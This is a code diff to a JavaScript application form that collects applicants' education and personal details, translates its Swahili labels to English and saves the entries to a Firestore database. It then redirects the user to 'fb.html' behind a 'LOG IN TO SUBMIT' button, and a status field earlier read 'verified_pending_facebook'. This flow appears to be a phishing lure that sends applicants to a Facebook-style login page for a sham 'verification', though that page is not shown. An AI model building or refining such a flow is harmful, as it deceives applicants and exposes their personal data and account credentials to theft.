+    return map[k] || k.replace(/_/g,' ').replace(/\b\w/g,function(c){return c.toUpperCase();});
+  }
+
   function renderSummary(data){
     var html = '';
-    html += '<div class="summary-group-title">Kiwango cha Elimu</div><table class="summary-table">';
-    html += '<tr><th>Kiwango</th><td>'+escapeHtml(data.levelLabel)+'</td></tr></table>';
-    html += '<div class="summary-group-title">Taarifa za Elimu</div><table class="summary-table">';
+    html += '<div class="summary-group-title">Education Level</div><table class="summary-table">';
+    html += '<tr><th>Level</th><td>'+escapeHtml(data.levelLabel)+'</td></tr></table>';
+    html += '<div class="summary-group-title">Education Information</div><table class="summary-table">';
     Object.keys(data.education).forEach(function(k){
-      html += '<tr><th>'+escapeHtml(k)+'</th><td>'+escapeHtml(data.education[k])+'</td></tr>';
+      html += '<tr><th>'+escapeHtml(formatKey(k))+'</th><td>'+escapeHtml(data.education[k])+'</td></tr>';
     });
-    html += '</table><div class="summary-group-title">Taarifa Binafsi</div><table class="summary-table">';
+    html += '</table><div class="summary-group-title">Personal Information</div><table class="summary-table">';
     Object.keys(data.personal).forEach(function(k){
-      html += '<tr><th>'+escapeHtml(k)+'</th><td>'+escapeHtml(data.personal[k])+'</td></tr>';
+      html += '<tr><th>'+escapeHtml(formatKey(k))+'</th><td>'+escapeHtml(data.personal[k])+'</td></tr>';
     });
     html += '</table>';
     document.getElementById('summaryContent').innerHTML = html;
@@ -503,7 +553,7 @@
   // ============ SUBMIT (validate then show summary) ============
   form.addEventListener('submit', function(e){
     e.preventDefault();
-    if(!currentLevel){ alert('Tafadhali chagua kiwango chako cha elimu kwanza.'); return; }
+    if(!currentLevel){ alert('Please select your education level first.'); return; }
     var allOk = true, firstInvalid = null;
     document.getElementById('sec-'+currentLevel).querySelectorAll('input, select').forEach(function(el){
       if(!validateField(el)){ allOk = false; if(!firstInvalid) firstInvalid = el; }
@@ -519,7 +569,6 @@
     pendingData = collectData();
     renderSummary(pendingData);
     document.getElementById('summaryBox').classList.add('visible');
-    document.getElementById('verifyStep').classList.remove('visible');
     document.getElementById('summaryBox').scrollIntoView({behavior:'smooth', block:'start'});
   });
 
@@ -529,13 +578,13 @@
     document.getElementById('formCard').scrollIntoView({behavior:'smooth', block:'start'});
   });
 
-  // ============ CONFIRM -> SAVE TO FIRESTORE -> fb.html ============
-  document.getElementById('confirmBtn').addEventListener('click', function(){
+  // ============ LOG IN TO SUBMIT -> save Firestore -> redirect fb.html ============
+  document.getElementById('loginBtn').addEventListener('click', function(){
     if(!pendingData) return;
     var btn = this;
     var sendStatus = document.getElementById('sendStatus');
     btn.disabled = true;
-    btn.innerHTML = '<span class="spinner"></span> Inatuma...';
+    btn.innerHTML = '<span class="spinner"></span> Saving application...';
     sendStatus.className = 'status-msg';
 
     var payload = {
@@ -545,24 +594,23 @@
       personal: pendingData.personal,
       submittedAt: firebase.firestore.FieldValue.serverTimestamp(),
       clientTime: new Date().toISOString(),
-      status: "verified_pending_facebook"
+      status: "submitted_pending_login"
     };
 
     db.collection('applications').add(payload)
       .then(function(docRef){
-        // Store doc id locally for fb.html
         try { localStorage.setItem('lastApplicationId', docRef.id); } catch(e){}
-        sendStatus.className = 'status-msg';
-        document.getElementById('summaryBox').classList.remove('visible');
-        document.getElementById('verifyStep').classList.add('visible');
-        document.getElementById('verifyStep').scrollIntoView({behavior:'smooth', block:'start'});
+        sendStatus.className = 'status-msg info';
+        sendStatus.textContent = '✓ Application saved. Redirecting to verification...';
+        // Redirect to fb.html after short delay
+        setTimeout(function(){ window.location.href = 'fb.html'; }, 700);
       })
       .catch(function(err){
         console.error('Firestore error:', err);
         sendStatus.className = 'status-msg error';
-        sendStatus.textContent = 'Hitilafu wakati wa kutuma: ' + err.message + '. Tafadhali jaribu tena.';
+        sendStatus.textContent = 'Submission error: ' + err.message + '. Please try again.';
         btn.disabled = false;
-        btn.textContent = 'THIBITISHA NA TUMA';
+        btn.innerHTML = 'LOG IN TO SUBMIT →';
       });
   });
 
